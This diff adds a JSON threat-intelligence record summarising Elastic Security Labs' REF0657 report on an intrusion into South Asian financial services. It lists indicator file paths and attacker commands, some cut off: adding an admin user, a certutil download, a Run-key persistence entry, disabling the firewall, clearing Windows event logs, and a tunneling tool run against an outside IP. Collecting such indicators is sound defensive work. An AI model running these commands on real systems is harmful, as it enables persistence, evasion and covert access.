@@ -1,0 +1,106 @@
+{
+ "id": "2024-01-31-elastic-labs-unmasking-a-financial-services-intrusion-ref0657",
+ "source": "elastic-labs",
+ "sourceName": "Elastic Security Labs",
+ "title": "Unmasking a Financial Services Intrusion: REF0657",
+ "url": "https://www.elastic.co/security-labs/threat-command/unmasking-financial-services-intrusion-ref0657",
+ "published": "2024-01-31",
+ "summary": "Elastic Security Labs details an intrusion leveraging open-source tooling and different post-exploitation techniques targeting the financial services industry in South Asia.",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup administrators helpdesk /add \\",
+   "program": "net.exe",
+   "section": "Lateral Movement + Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\Windows\\system32\\cmd.exe\" /c certutil -urlcache -split -f \\",
+   "program": "cmd.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\users\\public\\downloads\\msvcp140.dll",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\" /v \\",
+   "program": "reg.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\McAfee\\TrendMicro\\ds_monitor.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKLM\\SYSTEM\\ControlSet001\\Control\\Terminal Server\\fDenyTSConnections",
+   "section": "Network/Registry/Logging Modifications"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "NetSh Advfirewall set allprofiles state off",
+   "program": "netsh.exe",
+   "section": "Network/Registry/Logging Modifications"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /Q /c REG ADD \"HKLM\\System\\CurrentControlSet\\Control\\Lsa\" \\",
+   "program": "cmd.exe",
+   "section": "Network/Registry/Logging Modifications"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /Q /c wevtutil.exe cl System 1> \\",
+   "program": "cmd.exe",
+   "section": "Network/Registry/Logging Modifications"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /Q /c wevtutil.exe cl Security 1> \\",
+   "program": "cmd.exe",
+   "section": "Network/Registry/Logging Modifications"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "c:\\programdata\\AppLaunch.exe",
+   "section": "Tunneling/Proxy Tools"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C C:\\Users\\Public\\Downloads\\ra.exe -d 149.104.23.176:80",
+   "program": "cmd.exe",
+   "section": "Tunneling/Proxy Tools"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "c:\\users\\public\\downloads\\ra.exe",
+   "section": "Tunneling/Proxy Tools"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\users\\public\\downloads\\ms_edge.exe",
+   "section": "Exfiltration"
+  }
+ ]
+}
